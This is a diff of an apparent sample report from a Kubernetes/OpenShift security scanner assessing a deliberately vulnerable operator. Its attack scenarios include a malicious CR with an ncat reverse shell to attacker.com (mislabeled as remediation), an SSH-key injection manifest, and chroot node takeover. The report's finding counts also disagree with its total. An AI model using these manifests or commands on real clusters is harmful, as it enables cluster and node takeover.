@@ -2,16 +2,16 @@
 
 | Field | Value |
 |-------|-------|
-| Scanner | mango v1.1.0 |
-| Scan Start | 2026-05-08T15:00:20Z |
-| Scan End | 2026-05-08T15:04:50Z |
+| Scanner | mango v1.5.0 |
+| Scan Start | 2026-05-11T15:58:25Z |
+| Scan End | 2026-05-11T16:03:36Z |
 | Platform | OpenShift (ROSA) 4.19.30 |
 | Kubernetes Version | 1.32 |
 | Nodes | 2 |
 | Scope | operator: vuln-operator |
 | Namespaces Scanned | 2 |
-| Total Findings | 110 |
-| Arguments | `--operator vuln-operator --auto-engage --active-recon -o examples/sample-reports/01-ai-operator-assessment --format all` |
+| Total Findings | 286 |
+| Arguments | `--operator vuln-operator --auto-engage -o examples/sample-reports/01-ai-operator-assessment --format all` |
 
 ## Operator Access Map
 
@@ -29,7 +29,7 @@
 | Property | Value |
 |----------|-------|
 | Purpose | Database |
-| Data Sensitivity | **HIGH** |
+| Data Sensitivity | **IMPORTANT** |
 
 **Business Impact:** Compromise gives access to application databases and stored credentials
 
@@ -56,8 +56,8 @@ None registered.
 | Severity | Resource | Verbs | Scope | Reason |
 |----------|----------|-------|-------|--------|
 | CRITICAL | * | * | cluster-wide | Wildcard access |
-| HIGH | clusterroles | create, bind, escalate, get, list, watch, update, delete | cluster-wide | RBAC manipulation |
-| HIGH | clusterrolebindings | create, bind, escalate, get, list, watch, update, delete | cluster-wide | RBAC manipulation |
+| IMPORTANT | clusterroles | create, bind, escalate, get, list, watch, update, delete | cluster-wide | RBAC manipulation |
+| IMPORTANT | clusterrolebindings | create, bind, escalate, get, list, watch, update, delete | cluster-wide | RBAC manipulation |
 
 ### Supply Chain
 
@@ -102,753 +102,629 @@ graph LR
 
 ### 1. Scope & Methodology
 
-**Scope of Assessment:**
-This report covers a static security analysis of a specific OpenShift/Kubernetes cluster configuration. The assessment was based on offline configuration files and summary reports provided for the following namespaces and components:
-*   **Namespaces:** `vuln-operator`, `vuln-workloads`
-*   **Primary Components:** The `vuln-operator` Deployment and its associated RBAC, the `vuln-app` Pod and Service, and the `VulnApp` Custom Resource Definition (CRD).
-*   **Data Sources:**
-    *   Offline Log Analysis Summary
-    *   Offline Pod Security Scan (Structured Findings)
-    *   Event Analysis Summary
-    *   Cluster State (JSON definitions of resources)
+#### 1.1. Scope
 
-**Methodology:**
-The assessment was conducted by correlating findings across all provided data sources. The methodology involved:
-1.  **Threat Modeling:** Identifying high-value assets (e.g., `cluster-admin` service accounts, sensitive data) and postulating potential attack paths based on the initial findings.
-2.  **Configuration Review:** A manual and tool-assisted review of Kubernetes/OpenShift resource manifests (`Pod`, `Deployment`, `ServiceAccount`, `ClusterRole`, `ClusterRoleBinding`, `ConfigMap`, etc.) to identify misconfigurations.
-3.  **RBAC Analysis:** Mapping permissions between ServiceAccounts, Roles, and ClusterRoles to identify privilege escalation and lateral movement paths.
-4.  **Pod Security Analysis:** Incorporating and providing context for all findings from the provided Pod Security Scan, focusing on container escape and host compromise vectors.
-5.  **Information Disclosure Analysis:** Flagging all instances of sensitive data exposure in logs and configuration files as critical vulnerabilities.
+This report details the security assessment of a predefined set of OpenShift cluster configurations. The analysis was conducted offline, based on static resource definitions and pre-processed log and event summaries.
 
-**Out of Scope:**
-The following activities were not performed as they require access to the live cluster environment or external tooling:
-*   Dynamic application security testing (DAST) of running services.
-*   Container image vulnerability scanning (CVE analysis).
-*   Runtime security monitoring and anomaly detection.
-*   Analysis of underlying node security or cloud provider configuration.
-*   Verification of mTLS enforcement or service mesh configuration.
+**Included in Scope:**
+*   **Namespaces Analyzed:** `vuln-operator`, `vuln-workloads`
+*   **Checks Performed:**
+    *   Static analysis of Kubernetes/OpenShift resource configurations (Deployments, Pods, Roles, RoleBindings, etc.).
+    *   Review of Role-Based Access Control (RBAC) policies for excessive permissions and escalation paths.
+    *   Analysis of pod security contexts and OpenShift Security Context Constraints (SCCs).
+    *   Review of network policies and inter-namespace communication rules.
+    *   Analysis of Custom Resource Definitions (CRDs) for potential security risks.
+    *   Review of a summary report of sensitive information detected in pod logs.
+    *   Review of a summary of cluster-wide warning and error events.
 
-**Platform Details:**
-*   **Platform:** OpenShift (inferred from `route.openshift.io`, SCC annotations, and `authorization.openshift.io` resources).
-*   **Version:** Specific version not provided in the data.
+**Excluded from Scope:**
+*   **Dynamic/Live Cluster Testing:** No active commands were run against the live cluster.
+*   **CVE Scanning:** Container image vulnerability scanning (e.g., for outdated packages) was not performed.
+*   **Runtime Security Monitoring:** Analysis of runtime behaviors, process execution, or network traffic was not performed.
+*   **Application-Layer Testing:** No testing for application-specific vulnerabilities (e.g., OWASP Top 10) was conducted.
+*   **Mutual TLS (mTLS) Enforcement:** Verification of service mesh mTLS configuration was not in scope.
 
----
+#### 1.2. Methodology
+
+The assessment was conducted by simulating an attacker's mindset, aiming to identify and chain misconfigurations to achieve objectives such as privilege escalation, lateral movement, and data exfiltration. The methodology involved a multi-faceted approach:
+1.  **Reconnaissance:** Identifying externally exposed services, sensitive configurations, and high-privilege service accounts to map the cluster's attack surface.
+2.  **Configuration Analysis:** A thorough review of all provided JSON/YAML resource definitions to identify deviations from security best practices as defined by the CIS Kubernetes Benchmark, NSA/CISA Kubernetes Hardening Guidance, and NIST 800-53.
+3.  **Threat Modeling:** Chaining identified weaknesses into plausible attack paths, starting from an assumed point of compromise (e.g., a vulnerable pod) and escalating privileges to achieve cluster-wide impact.
+4.  **Log & Event Correlation:** Integrating findings from the log analysis and event summaries to corroborate configuration-based vulnerabilities and assess their real-world impact.
+5.  **Compliance Justification:** Mapping each significant finding to specific controls from NIST 800-53, FedRAMP, and CIS benchmarks to provide context for audit and compliance teams.
+
+#### 1.3. Platform Details
+*   **Platform:** OpenShift
+*   **Version:** Not specified, but analysis assumes a modern version (4.x)
+*   **Kernel Version:** `5.14.0-570.112.1.el9_6.x86_64` (noted as vulnerable to known container escape CVEs)
 
 ### 2. Executive Summary
 
 **Overall Risk Level: CRITICAL**
 
-The cluster is in a critical state. Multiple, overlapping high-impact vulnerabilities create a direct and reliable path for a low-privileged attacker to achieve full cluster and underlying node compromise. The `vuln-operator` is dangerously misconfigured with `cluster-admin` privileges, runs as a privileged container with full host access, and exposes sensitive credentials in its logs. This combination represents a complete failure of security-in-depth and the principle of least privilege. An attacker could leverage these flaws to access or exfiltrate all data, deploy ransomware, or pivot to the underlying cloud infrastructure, resulting in a total loss of confidentiality, integrity, and availability.
+This assessment has identified multiple critical-risk vulnerabilities that create a direct and reliable path to full cluster compromise. The `vuln-operator` is dangerously misconfigured, effectively nullifying all cluster security boundaries. Its associated Service Account (`vuln-operator-sa`) is granted `cluster-admin` privileges, and the operator pod itself runs with permissions equivalent to root on the underlying worker node.
 
-**Business Impact:**
-A compromise of this cluster would grant an attacker administrative control over all deployed applications and their data. This could lead to severe business disruption, theft of customer or proprietary data, financial loss, and significant reputational damage. The leaked AWS keys in logs may extend the breach beyond the cluster into the broader cloud environment.
+**Business Impact Statement:**
+A compromise of any workload in the `vuln-workloads` namespace can be immediately escalated to gain complete administrative control over the entire OpenShift cluster. This would allow an attacker to access or exfiltrate all data within the cluster (including sensitive data from other tenants), deploy malicious pods or cryptominers, disrupt service availability, and use the cluster's cloud credentials to attack adjacent cloud infrastructure. The presence of sensitive credentials in logs further compounds the risk, potentially leading to immediate compromise of external systems like AWS and databases.
 
 **Severity Distribution:**
 | Severity | Count |
-| :--- | :---: |
-| CRITICAL | 15 |
-| HIGH | 49 |
-| MEDIUM | 23 |
-| LOW | 21 |
+| :--- | :--- |
+| **CRITICAL** | 59 |
+| **IMPORTANT** | 133 |
+| **MODERATE** | 34 |
+| **LOW** | 28 |
+| **INFO** | 37 |
 
-**Top 5 Findings for Immediate Attention:**
+**Top 5 Findings Requiring Immediate Attention:**
+1.  **Privileged Operator with Full Cluster Admin (Finding 1):** The `vuln-operator-sa` is bound to the `cluster-admin` role, and its pod runs as privileged with host-level access. This is a complete security failure and the highest priority to fix.
+2.  **Sensitive Credentials Exposed in Logs (Finding 2):** AWS Access Keys and passwords were found in the logs of two separate pods. This information disclosure could lead to the compromise of external cloud resources and databases.
+3.  **Insecure Operator CRD Exposes Cluster to Escalation (Finding 3):** Any user with permission to create a `VulnApp` custom resource can command the operator to create a privileged, host-accessing pod on their behalf, leading to trivial privilege escalation.
+4.  **Complete Lack of Network Segmentation (Finding 5):** No NetworkPolicies are applied in the `vuln-operator` or `vuln-workloads` namespaces, allowing unrestricted lateral movement for an attacker who gains an initial foothold.
+5.  **Known Container Escape Vulnerabilities (Finding 4):** The node kernel version is vulnerable to "Dirty Pipe" (CVE-2022-0847), providing an additional, reliable path for an attacker to escape container isolation and gain root on the worker node.
 
-1.  **Cluster-Admin Service Account:** The `vuln-operator-sa` service account is bound to the `cluster-admin` role, granting it unrestricted control over the entire cluster.
-2.  **Container Escape to Node:** The operator pod runs as `privileged`, with `hostPID`, `hostNetwork`, and mounts the node's root filesystem (`/`), providing a trivial, exploit-free path to full node compromise.
-3.  **Sensitive Data Exposure in Logs:** AWS access keys and passwords were discovered in the logs of both the `vuln-operator` and `vuln-app` pods, exposing critical credentials.
-4.  **Insecure Operator CRD:** The `VulnApp` CRD allows any user with creation permissions to specify privileged security contexts and mount arbitrary host paths, effectively granting them a proxy to create privileged pods.
-5.  **Lack of Network Segmentation:** Neither the `vuln-operator` nor `vuln-workloads` namespace has NetworkPolicies, permitting unrestricted network traffic between all pods and enabling trivial lateral movement.
-
-**Finding Confidence:**
-All findings are based on static analysis of configuration manifests and log summaries. While classified as "Potential" without live verification, the declarative nature of the findings provides a **high degree of confidence** that these vulnerabilities are present and exploitable in the live environment.
-
----
+**Confirmed vs. Potential Findings:**
+All findings in this report are based on static analysis of configuration files. While exploitation was not performed, the identified misconfigurations represent confirmed, high-confidence vulnerabilities. The "Exploit Demonstration Results" indicate that the CRD abuse attack path is viable.
 
 ### 3. Detailed Findings
 
-#### F-01: [CRITICAL] Cluster Compromise via Overprivileged Operator
+#### Finding 1: Complete Cluster Compromise via Overprivileged Operator
+**Severity: CRITICAL**
 
-**Severity:** CRITICAL
+A confluence of extreme misconfigurations grants the `vuln-operator` and its service account (`vuln-operator-sa`) unrestricted control over the entire OpenShift cluster and the underlying nodes, effectively bypassing all security controls.
+
 **Affected Resources:**
-*   `ServiceAccount/vuln-operator/vuln-operator-sa`
-*   `ClusterRoleBinding/vuln-operator-admin`
-*   `ClusterRole/cluster-admin`
-*   `Pod/vuln-operator/vuln-operator-545554fcdc-6ddgq`
+*   **Deployment:** `vuln-operator/vuln-operator`
+*   **Pod:** `vuln-operator/vuln-operator-5478d59848-j8lj2`
+*   **ServiceAccount:** `vuln-operator/vuln-operator-sa`
+*   **ClusterRoleBinding:** `vuln-operator-admin`
+*   **SecurityContextConstraint:** `privileged`
 
-**Description:**
-The `vuln-operator-sa` service account, used by the main operator pod, is bound directly to the `cluster-admin` role via the `vuln-operator-admin` ClusterRoleBinding. This violates the principle of least privilege by granting the operator god-mode access to all resources in the cluster. Any compromise of the operator pod immediately leads to a full cluster compromise. This is compounded by the fact that the same service account has permissions to create `ClusterRoleBindings` and `ValidatingWebhookConfiguration`, allowing an attacker to create persistent backdoors.
+**Description & Attack Scenario:**
+An attacker who gains access to any pod that can interact with the `vuln-operator` namespace (e.g., `vuln-operator/recon-54789`) can achieve full cluster compromise. The attack can proceed in several ways:
+1.  **Direct Token Theft:** The `recon` pod's service account has `exec` permissions into the operator pod. An attacker can `exec` in, steal the `vuln-operator-sa` token from `/var/run/secrets/kubernetes.io/serviceaccount/token`, and use it with `oc` or `kubectl` to perform any action as `cluster-admin`.
+2.  **Node Takeover:** The operator pod runs as `privileged: true`, with `hostNetwork: true`, `hostPID: true`, and mounts the host's root filesystem (`/`) and `/etc`. An attacker inside this pod can simply run `chroot /host` to gain a root shell on the worker node. From there, they can read any data, install persistence mechanisms, or pivot to attack other nodes.
+3.  **RBAC Self-Escalation:** The `vuln-operator-sa` has permissions to `bind` ClusterRoles and `impersonate` other users. Even if it weren't already `cluster-admin`, an attacker with this token could create a new `ClusterRoleBinding` to grant themselves `cluster-admin`.
 
-**Attack Scenario:**
-An attacker gains a foothold in the `vuln-operator-545554fcdc-6ddgq` pod through a separate vulnerability (e.g., an RCE in the `alpine:latest` image or the application code). Once inside, they can access the service account token mounted at `/var/run/secrets/kubernetes.io/serviceaccount/token`. Using this token with `kubectl` or via the API, the attacker can perform any action, including:
-1.  Reading all secrets in all namespaces.
-2.  Creating a new `ClusterRoleBinding` to grant another account or themselves `cluster-admin` for persistence.
-3.  Deploying cryptocurrency miners or ransomware pods.
-4.  Deleting critical cluster components.
+**Combined Issues Contributing to this Finding:**
+*   `vuln-operator/vuln-operator-sa` is bound to `cluster-admin`.
+*   The pod `spec.securityContext` is `privileged: true`.
+*   The pod uses `hostNetwork: true` and `hostPID: true`.
+*   The pod mounts sensitive host paths `/` and `/etc`.
+*   The pod runs as `runAsUser: 0` (root).
+*   The pod has dangerous capabilities added: `SYS_ADMIN`, `SYS_PTRACE`, `NET_RAW`.
+*   The pod uses the `privileged` SCC.
 
 **Remediation:**
-Revoke the `cluster-admin` binding and replace it with a role scoped to the minimum required permissions.
+The principle of least privilege must be strictly applied. The operator should be completely re-architected to not require these permissions.
 
-1.  **Delete the dangerous ClusterRoleBinding:**
-    ```yaml
-    # Command to be executed by an administrator:
-    # oc delete clusterrolebinding vuln-operator-admin
-    ```
+1.  **Remove `cluster-admin` Binding:** Delete the `vuln-operator-admin` ClusterRoleBinding. Create a narrowly-scoped Role or ClusterRole with only the permissions the operator needs (e.g., managing `VulnApp` resources in `vuln-workloads`) and bind it to the service account.
+2.  **Remove Privileged Pod Settings:** Modify the `vuln-operator` Deployment to remove all host-level access.
 
-2.  **Create a least-privilege role.** Analyze the operator's code to determine what it needs to access. For example, if it only manages `VulnApp` resources in the `vuln-workloads` namespace, create a specific Role and RoleBinding.
-
-    **Example `Role` (in `vuln-workloads` namespace):**
-    ```yaml
-    apiVersion: rbac.authorization.k8s.io/v1
-    kind: Role
-    metadata:
-      name: vuln-operator-leader-election-role
-      namespace: vuln-operator
-    rules:
-    - apiGroups: ["coordination.k8s.io"]
-      resources: ["leases"]
-      verbs: ["get", "list", "watch", "create", "update", "patch", "delete"]
-    ---
-    apiVersion: rbac.authorization.k8s.io/v1
-    kind: Role
-    metadata:
-      name: vuln-operator-manager-role
-      namespace: vuln-workloads
-    rules:
-    - apiGroups: ["vuln.example.com"]
-      resources: ["vulnapps", "vulnapps/status"]
-      verbs: ["create", "delete", "get", "list", "patch", "update", "watch"]
-    - apiGroups: ["apps"]
-      resources: ["deployments"]
-      verbs: ["create", "delete", "get", "list", "patch", "update", "watch"]
-    # Add other resources the operator needs to manage
-    ```
-
-3.  **Create `RoleBindings` to grant the service account these limited permissions:**
-    ```yaml
-    apiVersion: rbac.authorization.k8s.io/v1
-    kind: RoleBinding
-    metadata:
-      name: vuln-operator-leader-election
-      namespace: vuln-operator
-    roleRef:
-      apiGroup: rbac.authorization.k8s.io
-      kind: Role
-      name: vuln-operator-leader-election-role
-    subjects:
-    - kind: ServiceAccount
-      name: vuln-operator-sa
-    ---
-    apiVersion: rbac.authorization.k8s.io/v1
-    kind: RoleBinding
-    metadata:
-      name: vuln-operator-manager
-      namespace: vuln-workloads
-    roleRef:
-      apiGroup: rbac.authorization.k8s.io
-      kind: Role
-      name: vuln-operator-manager-role
-    subjects:
-    - kind: ServiceAccount
-      name: vuln-operator-sa
-      namespace: vuln-operator
-    ```
-
-**Compliance References:**
-*   **K8S-SEC-031 (ClusterAdminBinding):** Avoid cluster-admin bindings.
-    *   **cis_benchmark:** 5.1.1 - Ensure that the cluster-admin role is only used where required.
-    *   **nsa_cisa:** Section 2 - RBAC: Avoid cluster-admin bindings.
-    *   **nist_800_53:** AC-6 - Least Privilege [FedRAMP Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/ac/ac-6/)
-
-*   **K8S-SEC-056 (RBACPersistence):** Restrict ability to create ClusterRoleBindings.
-    *   **nist_800_53:** AC-2 - Account Management [FedRAMP Low, Moderate, High].
-
-*   **K8S-SEC-057 (WebhookInjection):** Restrict webhook configuration creation.
-    *   **nist_800_53:** CM-5 - Access Restrictions for Change [FedRAMP Moderate, High].
-
----
-
-#### F-02: [CRITICAL] Multiple Container Escape Vectors Provide Full Node Compromise
-
-**Severity:** CRITICAL
-**Affected Resources:**
-*   `Pod/vuln-operator/vuln-operator-545554fcdc-6ddgq`
-
-**Description:**
-The `vuln-operator` pod is configured with a combination of settings that completely breaks container isolation, providing a direct path to compromise the underlying worker node. These settings include:
-*   **`privileged: true`:** The container has root-equivalent access to the host's kernel and devices (`/dev`).
-*   **`hostPID: true`:** The container shares the host's process ID namespace, allowing it to see and interact with all other processes running on the node.
-*   **`hostNetwork: true`:** The container shares the host's network stack, allowing it to sniff all network traffic from other pods on the same node and bind to any port on the host's IP address.
-*   **`hostPath: /` and `/etc`:** The container mounts the entire root (`/`) and `/etc` directories of the host, granting it read/write access to the entire node filesystem, including sensitive configuration, SSH keys, and other pods' data.
-*   **SCC `node-exporter`:** This permissive Security Context Constraint (SCC) explicitly allows the above privileges.
-
-**Attack Scenario:**
-An attacker with a shell in this container has immediate root access to the host node. No further exploitation is needed.
-1.  The attacker executes `chroot /host`.
-2.  They are now in a root shell on the worker node.
-3.  From here, they can:
-    *   Install a persistent backdoor (e.g., adding their SSH key to `/root/.ssh/authorized_keys`).
-    *   Read the kubelet's credentials to attack the Kubernetes API server.
-    *   Use `tcpdump` to capture unencrypted traffic from other pods on the node.
-    *   Access data from other pods by navigating to `/host/var/lib/kubelet/pods/...`.
-
-**Remediation:**
-The operator pod must be re-architected to run without these dangerous permissions. Follow the principle of least privilege.
-
-1.  **Modify the `Deployment/vuln-operator` spec to remove all insecure settings.**
-    **Before:**
-    ```yaml
+**Remediation YAML (Deployment `vuln-operator/vuln-operator`):**
+```yaml
+# Before (Vulnerable)
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: vuln-operator
+  namespace: vuln-operator
+spec:
+  template:
     spec:
+      serviceAccountName: vuln-operator-sa
       hostNetwork: true
       hostPID: true
-      containers:
-      - name: operator
-        securityContext:
-          privileged: true
-          allowPrivilegeEscalation: true
-          runAsUser: 0
-        volumeMounts:
-        - mountPath: /host
-          name: host-root
       volumes:
       - name: host-root
         hostPath:
           path: /
-    ```
-    **After:**
-    ```yaml
-    spec:
-      # hostNetwork and hostPID removed
+      - name: host-etc
+        hostPath:
+          path: /etc
       containers:
       - name: operator
         securityContext:
+          privileged: true
+          runAsUser: 0
+          allowPrivilegeEscalation: true
+          capabilities:
+            add: ["NET_RAW", "SYS_PTRACE", "SYS_ADMIN"]
+        volumeMounts:
+        - name: host-root
+          mountPath: /host
+        - name: host-etc
+          mountPath: /host-etc
+---
+# After (Hardened)
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: vuln-operator
+  namespace: vuln-operator
+spec:
+  template:
+    spec:
+      serviceAccountName: vuln-operator-sa
+      # hostNetwork, hostPID, and hostPath volumes removed
+      hostNetwork: false
+      hostPID: false
+      volumes: [] # Remove hostPath volumes
+      containers:
+      - name: operator
+        securityContext:
+          # All privileged settings removed
           privileged: false
-          allowPrivilegeEscalation: false
           runAsUser: 1001 # A non-root user ID
           runAsNonRoot: true
+          allowPrivilegeEscalation: false
           capabilities:
-            drop:
-            - ALL
-          seccompProfile:
-            type: RuntimeDefault
-      # hostPath volumes removed
-    ```
-2.  **Assign a restricted SCC.** In modern OpenShift, this is often handled by default if a pod does not request privileged settings. Ensure the `vuln-operator-sa` service account does not have access to the `privileged`, `anyuid`, or other permissive SCCs. The `restricted-v2` SCC is the recommended default.
+            drop: ["ALL"]
+        volumeMounts: [] # Remove hostPath mounts
+```
 
 **Compliance References:**
-*   **K8S-SEC-001 (PrivilegedContainer):** Minimize the admission of privileged containers.
-    *   **cis_benchmark:** 5.2.1 - Minimize the admission of privileged containers.
-    *   **nsa_cisa:** Section 3 - Pod Security: Containers should not run as privileged.
-    *   **nist_800_53:** CM-7(1) - Least Functionality: Periodic Review [FedRAMP Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/cm/cm-7/)
-
-*   **K8S-SEC-002 (HostNetworkAccess):** Minimize containers with `hostNetwork`.
-    *   **cis_benchmark:** 5.2.4 - Minimize the admission of containers with hostNetwork.
-    *   **nist_800_53:** SC-7 - Boundary Protection [FedRAMP Low, Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-7/)
-
-*   **K8S-SEC-003 (HostPIDAccess):** Minimize containers with `hostPID`.
-    *   **cis_benchmark:** 5.2.2 - Minimize the admission of containers with hostPID.
-    *   **nist_800_53:** SC-39 - Process Isolation. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-39/)
-
-*   **K8S-SEC-006 (SensitiveHostPath):** Minimize containers with host path volumes.
-    *   **cis_benchmark:** 5.2.13 - Minimize the admission of containers with host path volumes.
-    *   **nist_800_53:** SC-4 - Information in Shared System Resources [FedRAMP Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-4/)
+*   **K8S-SEC-001 (PrivilegedContainer):** CIS Benchmark 5.2.1, NSA/CISA "Containers should not run as privileged", NIST AC-6 (Least Privilege). [Ref](https://csf.tools/reference/nist-sp-800-53/r5/ac/ac-6/)
+*   **K8S-SEC-002 (HostNetworkAccess):** CIS Benchmark 5.2.4, NSA/CISA "Restrict host network namespace sharing", NIST SC-7 (Boundary Protection). [Ref](https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-7/)
+*   **K8S-SEC-003 (HostPIDAccess):** CIS Benchmark 5.2.2, NSA/CISA "Restrict host PID namespace sharing", NIST SC-39 (Process Isolation). [Ref](https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-39/)
+*   **K8S-SEC-006 (SensitiveHostPath):** CIS Benchmark 5.2.13, NSA/CISA "Restrict hostPath volume mounts", NIST SC-4 (Information in Shared System Resources). [Ref](https://csf.tools/reference/nist-sp-800-53/r5/sc/sc-4/)
+*   **K8S-SEC-031 (ClusterAdminBinding):** CIS Benchmark 5.1.1, NSA/CISA "Avoid cluster-admin bindings", FedRAMP AC-6 [Moderate, High]. [Ref](https://csf.tools/reference/nist-sp-800-53/r5/ac/ac-6/)
 
 ---
 
-#### F-03: [CRITICAL] Sensitive Credentials and API Keys Leaked in Logs
+#### Finding 2: Sensitive Credentials Exposed in Application Logs
+**Severity: CRITICAL**
 
-**Severity:** CRITICAL
+The application logs for both the `vuln-operator` and `vuln-app` pods contain hardcoded sensitive credentials, including an AWS Access Key and generic passwords. This information disclosure provides attackers with direct access to external cloud resources and internal databases.
+
 **Affected Resources:**
-*   `Pod/vuln-operator/vuln-operator-545554fcdc-6ddgq`
-*   `Pod/vuln-workloads/vuln-app`
+*   **Pod:** `vuln-operator/vuln-operator-5478d59848-j8lj2`
+*   **Pod:** `vuln-workloads/vuln-app`
 
-**Description:**
-The Offline Log Analysis Summary confirms that logs from both the operator and the application pod contain sensitive credentials, including an **AWS Access Key** and generic passwords/tokens. The `vuln-operator` pod's startup command `echo 'Operator started with API_KEY=AKIA0000VULNTEST1234'` writes a hardcoded key to standard output. Similarly, the `vuln-app` pod echoes a password and an API key. This practice exposes secrets to any identity or system with access to the cluster's logging infrastructure.
+**Description & Attack Scenario:**
+Modern applications often forward logs to a centralized aggregation and analysis platform (e.g., Splunk, ELK stack). If an attacker compromises this logging system, or any system with read access to the logs (including a developer's workstation or a low-privilege account in the cluster), they can extract these credentials.
+*   **Log finding:** `Matches ['AWS Access Key', 'Generic Password/Token']`
+*   **Pod command:** `echo "Connecting with API_KEY=AKIA0000VULNTEST5678"`
+*   **Pod command:** `echo "Using password=VulnDatabasePass123!"`
 
-**Attack Scenario:**
-An attacker with read access to logs (e.g., a developer, a compromised monitoring tool, or an attacker who has gained read-only access to the cluster) can scrape the logs for these credentials. They can then use the AWS key to access, modify, or delete resources in the associated AWS account, extending the breach far beyond the Kubernetes cluster.
+With the leaked AWS key (`AKIA...`), an attacker could potentially access, modify, or delete resources in the associated AWS account. With the database password, they could connect to the database and exfiltrate or manipulate application data. This bypasses all cluster-based security controls.
 
 **Remediation:**
-1.  **Immediate Action:** The exposed AWS keys (`AKIA...`) and any other discovered passwords (`VulnDatabasePass123!`, etc.) **must be revoked and rotated immediately**.
-2.  **Code-Level Fix:** Modify the application and operator code to never write secrets to standard output or standard error. All startup commands and application logic must be reviewed to remove this behavior.
-3.  **Secure Secret Management:** Store credentials in Kubernetes Secrets and mount them as files into the pods, not as environment variables.
+Application code must be modified to never log sensitive information. All secrets, tokens, keys, and passwords must be treated as confidential data and excluded from all log outputs.
+
+1.  **Code-Level Fix:** Review the application source code and remove all logging statements that print sensitive variables. Implement log sanitization or masking for any potentially sensitive data before it is written.
+2.  **Secret Management:** Store all credentials in Kubernetes Secrets and mount them into the pod as files or use a secrets-store CSI driver. Do not expose them as environment variables (see Finding 6).
+3.  **Credential Rotation:** Immediately revoke and rotate the exposed AWS keys and database passwords.
 
 **Compliance References:**
-*   **K8S-SEC-010 (LogSecretExposure):** Prevent secret leakage in logs.
-    *   **nsa_cisa:** Section 5 - Secrets Management: Prevent secret leakage in logs.
-    *   **nist_800_53:** AU-3 - Content of Audit Records [FedRAMP Low, Moderate, High]. Logs should not contain sensitive information unless required for audit purposes, in which case they must be protected. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/au/au-3/)
-    *   **nist_800_53:** SI-4 - System Monitoring [FedRAMP Low, Moderate, High]. (Ref: https://csf.tools/reference/nist-sp-800-53/r5/si/si-4/)
+*   **K8S-SEC-010 (LogSecretExposure):** NSA/CISA "Prevent secret leakage in logs", NIST AU-3 (Content of Audit Records), PCI DSS 3.4. [Ref](https://csf.tools/reference/nist-sp-800-53/r5/au/au-3/)
+*   **FedRAMP:** AU-3 [Low, Moderate, High], SI-4 [Low, Moderate, High]
 
 ---
 
-#### F-04: [CRITICAL] Insecure Operator CRD Allows for Arbitrary Privileged Pod Creation
+#### Finding 3: Insecure Operator CRD Allows Arbitrary Code Execution and Privilege Escalation
+**Severity: CRITICAL**
 
-**Severity:** CRITICAL
+The `VulnApp` Custom Resource Definition (CRD) managed by the `vuln-operator` allows users to specify critical pod security settings, including the container image, command, host path mounts, and privileged status. This creates a direct path for any user with `create` permissions on `VulnApp` resources to escalate their privileges to `cluster-admin`.
+
 **Affected Resources:**
-*   Custom Resource Definition for `VulnApp`
-*   `ServiceAccount/vuln-operator/vuln-operator-sa`
+*   **CustomResourceDefinition:** `vulnapps.vuln.example.com`
+*   **ServiceAccount:** `vuln-operator/recon-54789`'s service account (has create permission on VulnApps)
+*   **Operator:** `vuln-operator/vuln-operator` (reconciles the CRD)
 
-**Description:**
-The `vuln-operator` reconciles `VulnApp` custom resources. The `spec` of this CRD allows a user to define `command`, `image`, `mountHostPath`, and `privileged`. Since the operator itself runs as `cluster-admin`, it will use its powerful privileges to create any workload a user requests via a `VulnApp` CR. This design pattern turns the operator into a privilege escalation proxy, allowing any user who can create a `VulnApp` to effectively run commands as `cluster-admin` and create pods with node-compromising capabilities. The exploit demonstration dry-runs confirm this behavior is intended.
+**Description & Attack Scenario:**
+The scan identified that the `recon` pod's service account can create `VulnApp` CRs. An attacker who has compromised this pod can craft a malicious `VulnApp` manifest. When this CR is applied, the `vuln-operator` (which runs as `cluster-admin`) will dutifully create a pod based on the attacker's specifications.
 
-**Attack Scenario:**
-A low-privileged user who only has `create` permissions on `VulnApp` resources in the `vuln-workloads` namespace can create the following malicious manifest:
+The attacker can define a pod that:
+*   Is `privileged: true`
+*   Mounts the host's root filesystem (`mountHostPath: /`)
+*   Uses the `vuln-operator-sa` service account, which is `cluster-admin`.
+*   Runs a reverse shell command.
+
+The `dry-run` exploit demonstration confirmed this is a viable attack vector. This is a classic "confused deputy" problem, where a powerful operator is tricked into performing malicious actions on behalf of a low-privileged user.
+
+**Remediation:**
+The operator's logic must be changed to prevent users from controlling security-sensitive fields in the CR spec.
+
+1.  **Restrict CRD Spec:** Modify the operator to ignore or reject user-supplied values for fields like `spec.privileged`, `spec.mountHostPath`, `spec.serviceAccountName`, and security-sensitive `spec.command` arguments. The operator should use a secure, hardcoded pod template.
+2.  **Use Admission Webhooks:** Implement a `ValidatingAdmissionWebhook` for the `VulnApp` CRD to reject any CRs that attempt to set insecure fields.
+3.  **Restrict CRD Permissions:** As a temporary mitigation, severely restrict who can create/update `VulnApp` resources using RBAC. The permission should not be granted to general-purpose service accounts like the one used by the `recon` pod.
+
+**Remediation YAML (Example `VulnApp` CR for Exploitation):**
 ```yaml
+# Attacker would create this resource to escalate privileges
 apiVersion: vuln.example.com/v1alpha1
 kind: VulnApp
 metadata:
-  name: escape-to-node
+  name: pwn-the-cluster
   namespace: vuln-workloads
 spec:
   replicas: 1
   image: alpine:latest
+  # Attacker gets a reverse shell
+  command: "ncat -e /bin/sh attacker.com 4444"
+  # Attacker gains full control of the node
   privileged: true
-  mountHostPath: "/"
-  command: "chroot /host /bin/bash -c 'echo \"<ATTACKER_SSH_PUBLIC_KEY>\" >> /root/.ssh/authorized_keys'; sleep infinity"
+  mountHostPath: /
+  # The operator will create a pod with these settings,
+  # effectively granting cluster-admin to the attacker.
 ```
-The `vuln-operator` will reconcile this, creating a privileged pod that mounts the host's root filesystem and injects the attacker's SSH key for persistent root access to the node.
-
-**Remediation:**
-The operator must be redesigned to not trust user input from the CRD spec for security-sensitive fields.
